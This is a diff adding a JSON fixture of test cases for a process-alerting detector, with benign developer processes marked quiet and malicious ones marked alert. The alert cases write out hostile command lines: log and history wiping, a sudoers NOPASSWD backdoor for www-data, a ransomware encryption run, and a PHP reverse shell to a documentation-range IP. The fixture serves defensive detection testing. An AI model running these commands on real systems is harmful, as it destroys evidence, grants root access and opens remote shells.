@@ -1,0 +1,134 @@
+[
+ {
+  "id": "n-agent-cli",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "helper-ai",
+   "image_path": "/home/u/.local/bin/helper-ai",
+   "command_line": "helper-ai --resume",
+   "signature_status": "Unsigned",
+   "parent": "zsh",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "203.0.113.200:443 ESTABLISHED",
+    "[2001:db8::99]:443 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "n-gradle",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "java",
+   "image_path": "/home/u/.sdkman/candidates/java/21/bin/java",
+   "command_line": "java -Xmx2g org.gradle.launcher.daemon.bootstrap.GradleDaemon 8.10",
+   "signature_status": "Unsigned",
+   "parent": "systemd",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": []
+  }
+ },
+ {
+  "id": "n-sync",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "syncthing",
+   "image_path": "/home/u/bin/syncthing",
+   "command_line": "syncthing serve --no-browser",
+   "signature_status": "Unsigned",
+   "parent": "systemd",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "198.51.100.31:22000 ESTABLISHED",
+    "198.51.100.32:22067 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "n-electron",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "notes",
+   "image_path": "/home/u/Apps/notes/notes",
+   "command_line": "/home/u/Apps/notes/notes --type=utility --utility-sub-type=network.mojom.NetworkService",
+   "signature_status": "Unsigned",
+   "parent": "notes",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "198.51.100.40:443 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "n-log-wipe",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "bash",
+   "image_path": "/usr/bin/bash",
+   "command_line": "bash -c rm -rf /var/log/* ; history -c ; unset HISTFILE",
+   "signature_status": "TrustedOther",
+   "parent": "sshd",
+   "flags": [],
+   "connections": []
+  }
+ },
+ {
+  "id": "n-sudoers",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "dash",
+   "image_path": "/usr/bin/dash",
+   "command_line": "sh -c echo 'www-data ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers",
+   "signature_status": "TrustedOther",
+   "parent": "apache2",
+   "flags": [],
+   "connections": []
+  }
+ },
+ {
+  "id": "n-ransom",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "locker",
+   "image_path": "/home/u/.local/share/sys/locker",
+   "command_line": "locker --encrypt /home/u --ext .locked --note PAY_BITCOIN.txt",
+   "signature_status": "Unsigned",
+   "parent": "bash",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": []
+  }
+ },
+ {
+  "id": "n-php-shell",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "php",
+   "image_path": "/usr/bin/php",
+   "command_line": "php -r $s=fsockopen('203.0.113.66',4444);exec('sh <&3 >&3 2>&3');",
+   "signature_status": "TrustedOther",
+   "parent": "nginx",
+   "flags": [],
+   "connections": [
+    "203.0.113.66:4444 ESTABLISHED"
+   ]
+  }
+ }
+]
